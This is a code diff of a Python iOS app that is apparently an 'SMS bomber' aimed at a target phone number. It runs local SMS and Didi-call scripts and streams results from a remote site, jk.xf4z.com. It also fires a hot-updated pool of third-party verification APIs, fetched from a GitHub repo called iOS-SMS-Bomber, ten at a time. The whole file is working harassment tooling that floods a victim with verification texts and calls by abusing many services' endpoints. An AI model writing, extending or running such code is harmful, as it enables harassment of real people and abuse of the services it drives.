@@ -1,14 +1,15 @@
-import asyncio
 import io
+import json
 import os
+import re
 import runpy
 import sys
 import threading
 import time
+import urllib.request
 
 import toga
-from toga.style import Pack
-from toga.style.pack import COLUMN, ROW
+from rubicon.objc import NSObject, objc_method
 
 # iOS 上强制使用 iOS 后端（防止误装/误选 cocoa 后端导致闪退）
 os.environ.setdefault("TOGA_BACKEND", "toga_iOS")
@@ -20,20 +21,56 @@ os.environ.setdefault("TOGA_BACKEND", "toga_iOS")
 SMS_ANSWERS = ["{phone}", "{phone}"]
 #   滴滴电话 input 顺序 = [请输入手机号]（仅 1 个 input，无菜单）
 DD_ANSWERS = ["{phone}"]
+# 本地双轨：与站点接口同时跑（1 轮起，可调）
+LOCAL_ROUNDS = 1
+LOCAL_INTERVAL = 0
+# 站点 SSE 接口（30 个接口由其服务端代跑，前端只收 result 事件）
+SSE_URL = "https://jk.xf4z.com/?stream=1&phone="
 # ================================================
 
 RES = os.path.dirname(os.path.abspath(__file__))
 SMS = os.path.join(RES, "短信测压.py")
 DD = os.path.join(RES, "滴滴电话.py")
+WEB = os.path.join(RES, "web", "index.html")
+APIS_LOCAL = os.path.join(RES, "apis.json")
+APIS_REMOTE = "https://raw.githubusercontent.com/Mianyang1999/iOS-SMS-Bomber/main/apis/unified-apis.json"
 
-RUNNING = {"v": False, "stop": False}
+RUNNING = {"v": False, "stop": False, "sse_resp": None}
 BUF = []
 _lock = threading.Lock()
+
+
+def load_api_pool():
+    """接口池：远程热更新优先，失败用内置副本。"""
+    try:
+        req = urllib.request.Request(APIS_REMOTE, headers={"User-Agent": "Mozilla/5.0"})
+        with urllib.request.urlopen(req, timeout=10) as r:
+            data = json.loads(r.read().decode("utf-8"))
+        if isinstance(data, list) and data:
+            log("[*] 接口池远程加载: %d 条" % len(data))
+            return data
+    except Exception:
+        pass
+    try:
+        with open(APIS_LOCAL, "r", encoding="utf-8") as f:
+            data = json.load(f)
+        log("[*] 接口池内置加载: %d 条" % len(data))
+        return data
+    except Exception:
+        return []
 
 
 def log(msg):
     with _lock:
         BUF.append("[%s] %s" % (time.strftime("%H:%M:%S"), msg))
+
+
+def crash_write(text):
+    try:
+        with open(os.path.expanduser("~/Documents/crash.log"), "a", encoding="utf-8") as f:
+            f.write("[%s] %s\n" % (time.strftime("%Y-%m-%d %H:%M:%S"), text))
+    except Exception:
+        pass
 
 
 _local = threading.local()
@@ -52,35 +89,24 @@ _FAKE = _FakeStdin()
 
 
 class _Tee:
-    def __init__(self, orig):
-        self.orig = orig
+    """脚本 stdout → crash.log + 成功判定收集。"""
+
+    def __init__(self, sink):
+        self.sink = sink
 
     def write(self, s):
         if s and s.strip():
-            import re as _re
-            s = _re.sub(r"\x1b\[[0-9;]*[A-Za-z]", "", str(s))  # 剥 ANSI 颜色码
-            for ln in s.rstrip("\n").split("\n"):
-                if not ln.strip():
-                    continue
-                if "taxd520" in ln or "TG官方频道" in ln:  # 过滤 TG 频道广告
-                    continue
-                log(ln)
+            for ln in str(s).rstrip("\n").split("\n"):
+                if ln.strip():
+                    self.sink(ln)
         return len(s)
 
     def flush(self):
-        try:
-            self.orig.flush()
-        except Exception:
-            pass
+        pass
 
     def isatty(self):
         return False
 
-
-try:
-    sys.stdout = _Tee(sys.stdout)
-except Exception:
-    pass
 
 try:
     os.system = lambda *a, **k: 0
@@ -209,190 +235,300 @@ def _install_fallbacks():
 _install_fallbacks()
 
 
-def run_script(path, name, prefill):
+def _install_crash_logger():
+    import traceback
+
+    def _hook(t, v, b):
+        crash_write("".join(traceback.format_exception(t, v, b)))
+
+    try:
+        sys.excepthook = _hook
+        threading.excepthook = lambda a: crash_write(
+            "".join(traceback.format_exception(a.exc_type, a.exc_value, a.exc_traceback))
+        )
+    except Exception:
+        pass
+
+
+_install_crash_logger()
+
+
+def run_script(path, name, prefill, sink):
+    """跑本地脚本；sink 收集输出行用于成功判定。返回 ok 布尔。"""
     _local.buf = io.StringIO(prefill)
     old = sys.stdin
     sys.stdin = _FAKE
+    ok = False
     try:
         runpy.run_path(path, run_name="__main__")
-        log("[*] %s 执行完毕。" % name)
+        ok = True
     except SystemExit:
-        log("[*] %s 执行完毕。" % name)
+        ok = True
     except Exception as e:
-        log("[!] %s 出错：%s" % (name, e))
+        sink("[!] %s 异常：%s" % (name, e))
     finally:
         sys.stdin = old
         _local.buf = None
+    return ok
 
 
-def worker(phone, rounds, interval):
+def local_track(phone, ui):
+    """本地短信+电话双轨：同时运行，逐轮注入结果行。"""
     def pf(answers):
         return "".join(
             (a.replace("{phone}", phone) if isinstance(a, str) else str(a)) + "\n"
             for a in answers
         ) + "\n" * 5
 
-    targets = [
-        ("短信测压", SMS, pf(SMS_ANSWERS)),
-        ("滴滴电话", DD, pf(DD_ANSWERS)),
-    ]
-    for i in range(1, rounds + 1):
+    for i in range(1, LOCAL_ROUNDS + 1):
         if RUNNING["stop"]:
             break
-        log("===== 第 %d/%d 轮 =====" % (i, rounds))
+        if LOCAL_ROUNDS > 1:
+            ui("window.appendNativeResult('本地双轨 第%d轮启动', true, '短信+电话并行')" % i)
         threads = []
-        for name, p, pre in targets:
-            if not os.path.isfile(p):
-                log("[!] 找不到 %s" % p)
+        results = {}
+
+        def track(name, path, prefill):
+            lines = []
+
+            def sink(ln):
+                lines.append(re.sub(r"\x1b\[[0-9;]*[A-Za-z]", "", ln))
+                if "状态码：200" in ln or "成功：" in ln or "成功:" in ln:
+                    results[name] = True
+                if "格式错误" in ln or "失败" in ln:
+                    results.setdefault(name, results.get(name, False))
+
+            ok = run_script(path, name, prefill, sink)
+            results[name] = bool(results.get(name)) or ok
+            # 关键行注入页面（最多 3 行，避免刷屏）
+            key_lines = [ln for ln in lines if ("状态码" in ln or "响应：" in ln or "执行数" in ln or "成功：" in ln)][:3]
+            for ln in key_lines:
+                ui("window.appendNativeResult(%s, %s, %s)" % (
+                    json.dumps(name + "·" + ln.strip()[:40], ensure_ascii=False),
+                    "true" if ("状态码：200" in ln or "成功：" in ln or "成功:" in ln) else "false",
+                    "null"))
+            results[name + "_done"] = True
+
+        for name, path, prefill in (
+            ("短信测压(本地)", SMS, pf(SMS_ANSWERS)),
+            ("滴滴电话(本地)", DD, pf(DD_ANSWERS)),
+        ):
+            if not os.path.isfile(path):
+                ui("window.appendNativeResult(%s, false, '缺少脚本')" % json.dumps(name, ensure_ascii=False))
                 continue
-            log("[*] 启动 %s ..." % name)
-            th = threading.Thread(target=run_script, args=(p, name, pre))
+            th = threading.Thread(target=track, args=(name, path, prefill))
             th.start()
             threads.append(th)
         for th in threads:
             th.join()
-        if RUNNING["stop"]:
-            break
-        if i < rounds and interval > 0:
-            log("本轮结束，等待 %.1f 秒 ..." % interval)
-            for _ in range(int(interval * 2)):
+        if i < LOCAL_ROUNDS and LOCAL_INTERVAL > 0:
+            for _ in range(int(LOCAL_INTERVAL * 2)):
                 if RUNNING["stop"]:
                     break
                 time.sleep(0.5)
-    RUNNING["v"] = False
-    RUNNING["stop"] = False
-    log("[OK] 已停止/全部完成。")
+
+
+def sse_track(phone, ui, done_ui):
+    """站点 SSE 代理：与原站前端逻辑 1:1（result/done/error）。"""
+    url = SSE_URL + phone
+    req = urllib.request.Request(url, headers={
+        "User-Agent": "Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15",
+        "Accept": "text/event-stream",
+    })
+    try:
+        resp = urllib.request.urlopen(req, timeout=90)
+    except Exception as e:
+        ui("window.finishUI(%s)" % json.dumps("错误：" + str(e)[:80], ensure_ascii=False))
+        return
+    RUNNING["sse_resp"] = resp
+    buf = ""
+    try:
+        while True:
+            if RUNNING["stop"]:
+                break
+            chunk = resp.read(1)
+            if not chunk:
+                break
+            buf += chunk.decode("utf-8", "ignore")
+            while True:
+                idx = buf.find("\n\n")
+                if idx < 0:
+                    break
+                frame, buf = buf[:idx], buf[idx + 2:]
+                ev = (re.search(r"event:\s*(.+)", frame) or [None, ""])[1].strip()
+                dm = re.search(r"data:\s*([\s\S]+)", frame)
+                if not dm:
+                    continue
+                data = dm.group(1).strip()
+                if ev == "result":
+                    try:
+                        d = json.loads(data)
+                    except Exception:
+                        continue
+                    ui("window.appendResult(%s)" % json.dumps(d, ensure_ascii=False))
+                elif ev == "error":
+                    try:
+                        msg = json.loads(data).get("msg", "连接错误")
+                    except Exception:
+                        msg = data[:80]
+                    done_ui("错误：" + msg)
+                    return
+                elif ev == "done":
+                    done_ui("全部完成")
+                    return
+        done_ui("连接已关闭" if RUNNING["stop"] else "全部完成")
+    except Exception as e:
+        done_ui("错误：" + str(e)[:80])
+    finally:
+        try:
+            resp.close()
+        except Exception:
+            pass
+        RUNNING["sse_resp"] = None
+
+
+def apis_track(phone, ui):
+    """全球接口池执行器：并发 10、超时 8s、2xx 判成功，逐条注入页面。"""
+    pool = load_api_pool()
+    if not pool:
+        ui("window.appendNativeResult('全球接口池', false, '加载失败')")
+        return
+    ui("window.appendNativeResult('全球接口池启动', true, '%d 条·并发10')" % len(pool))
+    sem = threading.Semaphore(10)
+    done_count = [0]
+
+    def one(i, item):
+        if RUNNING["stop"]:
+            return
+        try:
+            with sem:
+                if RUNNING["stop"]:
+                    return
+                method = (item.get("method") or "GET").upper()
+                url = item.get("url", "").replace("{phone}", phone).replace("{target}", phone)
+                hdrs = {"User-Agent": "Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X)"}
+                for k, v in (item.get("headers") or {}).items():
+                    try:
+                        hdrs[k] = str(v).replace("{phone}", phone).replace("{target}", phone)
+                    except Exception:
+                        pass
+                params = item.get("params") or {}
+                qs = "&".join(
+                    "%s=%s" % (k, urllib.parse.quote(str(v).replace("{phone}", phone).replace("{target}", phone)))
+                    for k, v in params.items()
+                )
+                if qs:
+                    url += ("&" if "?" in url else "?") + qs
+                body = item.get("body")
+                data = None
+                if body is not None:
+                    bs = json.dumps(body, ensure_ascii=False) if isinstance(body, (dict, list)) else str(body)
+                    data = bs.replace("{phone}", phone).replace("{target}", phone).encode("utf-8")
+                    hdrs.setdefault("Content-Type", "application/x-www-form-urlencoded")
+                ok = False
+                code = 0
+                try:
+                    r = urllib.request.Request(url, data=data, headers=hdrs, method=method)
+                    with urllib.request.urlopen(r, timeout=8) as resp:
+                        code = resp.status
+                except urllib.error.HTTPError as he:
+                    code = he.code
+                except Exception:
+                    code = 0
+                ident = str(item.get("identifier") or "")
+                if ident.upper() == "2XX":
+                    ok = 200 <= code < 300
+                else:
+                    ok = 200 <= code < 300
+                done_count[0] += 1
+                ui("window.appendNativeResult(%s, %s, %s)" % (
+                    json.dumps("池#%d %s" % (i, str(item.get("name"))[:18]), ensure_ascii=False),
+                    "true" if ok else "false",
+                    json.dumps("HTTP %s" % code if code else "网络失败", ensure_ascii=False),
+                ))
+        except Exception:
+            pass
+
+    import urllib.parse
+    threads = []
+    for i, item in enumerate(pool, 1):
+        th = threading.Thread(target=one, args=(i, item), daemon=True)
+        th.start()
+        threads.append(th)
+    for th in threads:
+        th.join()
+    if not RUNNING["stop"]:
+        ui("window.appendNativeResult('全球接口池完成', true, '%d/%d 条已执行')" % (done_count[0], len(pool)))
+
+
+class BridgeHandler(NSObject):
+    """WKScriptMessageHandler：JS window.webkit.messageHandlers.bridge.postMessage(...)"""
+
+    @objc_method
+    def userContentController_didReceiveScriptMessage_(self, controller, msg):
+        try:
+            text = str(msg.body)
+        except Exception:
+            return
+        if text.startswith("start:") and RUNNING["v"]:
+            return
+        if text.startswith("start:"):
+            phone = text[6:].strip()
+            RUNNING.update(v=True, stop=False)
+            ui = self.interface._impl_inject
+            ui("window.appendNativeResult('已启动：站点30接口 + 本地短信/电话并行', true, null)")
+            threading.Thread(target=sse_track, args=(phone, ui, ui), daemon=True).start()
+            threading.Thread(target=local_track, args=(phone, ui), daemon=True).start()
+            threading.Thread(target=apis_track, args=(phone, ui), daemon=True).start()
+        elif text == "stop":
+            RUNNING["stop"] = True
+            resp = RUNNING.get("sse_resp")
+            if resp:
+                try:
+                    resp.close()
+                except Exception:
+                    pass
 
 
 class ToolboxApp(toga.App):
     def startup(self):
-        # 该方法在 UIApplicationMain 之后由 PythonAppDelegate.didFinishLaunching
-        # → create() → _startup() 调用；任何异常都落盘再抛出，确保 crash.log
-        # 能记录 didFinishLaunching 阶段的问题（否则会被 rubicon 吞进 syslog）。
         try:
-            self._build_ui()
+            html = open(WEB, "r", encoding="utf-8").read()
         except Exception:
-            import traceback
-            try:
-                with open(os.path.expanduser("~/Documents/crash.log"), "a", encoding="utf-8") as f:
-                    f.write("[didFinishLaunching-startup] " + traceback.format_exc() + "\n")
-            except Exception:
-                pass
-            raise
-
-    def _build_ui(self):
-        box = toga.Box(style=Pack(direction=COLUMN, padding_top=12, padding_bottom=12, padding_left=12, padding_right=12))
-
-        self.phone = toga.TextInput(placeholder="目标手机号", style=Pack(padding_bottom=8))
-        row = toga.Box(style=Pack(direction=ROW, padding_bottom=8))
-        self.rounds = toga.TextInput(value="999", placeholder="轮数", style=Pack(flex=1, padding_right=8))
-        self.interval = toga.TextInput(value="60", placeholder="间隔秒", style=Pack(flex=1))
-        row.add(self.rounds)
-        row.add(self.interval)
-
-        btns = toga.Box(style=Pack(direction=ROW, padding_bottom=8))
-        self.start_btn = toga.Button("▶ 开始", on_press=self.on_start, style=Pack(flex=1, padding_right=8))
-        stop_btn = toga.Button("⏹ 停止", on_press=self.on_stop, style=Pack(flex=1))
-        btns.add(self.start_btn)
-        btns.add(stop_btn)
-
-        self.out = toga.MultilineTextInput(readonly=True, placeholder="运行日志会显示在这里", style=Pack(flex=1))
-
-        box.add(self.phone)
-        box.add(row)
-        box.add(btns)
-        box.add(self.out)
+            html = "<html><body><h3>web/index.html 缺失</h3></body></html>"
+            crash_write("web/index.html 读取失败")
 
         self.main_window = toga.MainWindow(title=self.formal_name)
-        self.main_window.content = box
+        self.webview = toga.WebView(
+            url=None,
+            on_webview_load=self._on_load,
+            style=toga.style.Pack(flex=1),
+        )
+        self.main_window.content = self.webview
         self.main_window.show()
 
-    def _flush(self):
-        with _lock:
-            pend = BUF[:]
-            BUF.clear()
-        if pend:
-            cur = self.out.value or ""
-            self.out.value = (cur + "\n".join(pend))[-50000:]
+        def inject(js):
+            try:
+                self.webview.evaluate_js(js)
+            except Exception as e:
+                crash_write("inject 失败: %s / %s" % (js[:80], e))
 
-    def _kick_log_task(self):
+        self._impl_inject = inject
+
+        # 原生脚本消息桥（toga 0.4.8 WebView 无 on_message，直接挂 WKWebView）
         try:
-            asyncio.ensure_future(self._log_loop())
-        except Exception:
-            self._start_timer()
+            self._bridge = BridgeHandler.alloc().init()
+            self._bridge.interface = self
+            ctrl = self.webview._impl.native.configuration.userContentController
+            ctrl.addScriptMessageHandler_name_(self._bridge, "bridge")
+        except Exception as e:
+            crash_write("bridge 注册失败: %s" % e)
 
-    async def _log_loop(self):
-        while True:
-            await asyncio.sleep(0.6)
-            self._flush()
+        self.webview.set_content("https://jk.xf4z.com/", html)
+        log("[*] 界面加载完成（站点同款页面，广告已去除）")
 
-    def _start_timer(self):
-        t = threading.Timer(0.8, self._timer_tick)
-        t.daemon = True
-        t.start()
-
-    def _timer_tick(self):
-        try:
-            self._flush()
-        except Exception:
-            pass
-        self._start_timer()
-
-    def on_start(self, widget):
-        if RUNNING["v"]:
-            log("[!] 已经在跑了")
-            self._flush()
-            return
-        phone = (self.phone.value or "").strip()
-        if not phone.isdigit():
-            log("[!] 请先在顶部输入正确的手机号")
-            self._flush()
-            return
-        try:
-            rounds = int(self.rounds.value or "1")
-            interval = float(self.interval.value or "0")
-        except ValueError:
-            rounds, interval = 1, 0
-        RUNNING.update(v=True, stop=False)
-        log("[*] 开始：手机号 %s，%d 轮，间隔 %s 秒" % (phone, rounds, interval))
-        self._flush()
-        threading.Thread(target=worker, args=(phone, rounds, interval), daemon=True).start()
-        self._kick_log_task()
-
-    def on_stop(self, widget):
-        RUNNING["stop"] = True
-        log("[*] 收到停止，本轮跑完即停。")
-        self._flush()
-
-
-def _install_crash_logger():
-    """崩溃日志写进 ~/Documents/crash.log，「文件」App 里可直接看。"""
-    import traceback
-
-    def _write(text):
-        try:
-            p = os.path.expanduser("~/Documents/crash.log")
-            with open(p, "a", encoding="utf-8") as f:
-                f.write("[%s] %s\n" % (time.strftime("%Y-%m-%d %H:%M:%S"), text))
-        except Exception:
-            pass
-
-    def _hook(t, v, b):
-        _write("".join(traceback.format_exception(t, v, b)))
-
-    try:
-        sys.excepthook = _hook
-        threading.excepthook = lambda a: _write(
-            "".join(traceback.format_exception(a.exc_type, a.exc_value, a.exc_traceback))
-        )
-    except Exception:
+    def _on_load(self, widget):
         pass
-    _write("app.py loaded, python=%s, toga=%s" % (
-        sys.version.split()[0], getattr(toga, "__version__", "?")
-    ))
-
-
-_install_crash_logger()
 
 
 def main():
